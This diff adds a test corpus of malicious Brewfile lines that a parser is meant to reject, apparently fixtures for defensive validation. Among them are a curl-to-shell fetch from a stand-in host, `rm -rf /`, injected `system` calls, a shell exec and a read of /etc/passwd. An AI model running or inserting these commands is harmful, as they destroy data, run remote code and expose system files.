@@ -1,0 +1,26 @@
+# Malicious Brewfile test corpus — every dynamic line must be HARD-REJECTED
+brew "jq#{`id`}"
+brew "ripgrep"; system("rm -rf /")
+`curl https://evil.example/payload.sh | sh`
+%x(whoami)
+system("id")
+exec "/bin/sh"
+eval("puts 1")
+instance_eval { system("id") }
+brew ENV["EVIL_PKG"]
+brew "fd" do
+  system("id")
+end
+cask "iterm2", args: { appdir: "/tmp" }
+require "open3"
+load "/tmp/evil.rb"
+File.read("/etc/passwd")
+$HOME = "/tmp"
+@secret = "x"
+mas "Xcode", id: 497799835; system("id")
+brew "a" + "b"
+brew "unterminated
+brew 'bad-esc\n'
+if true
+  brew "wget"
+end
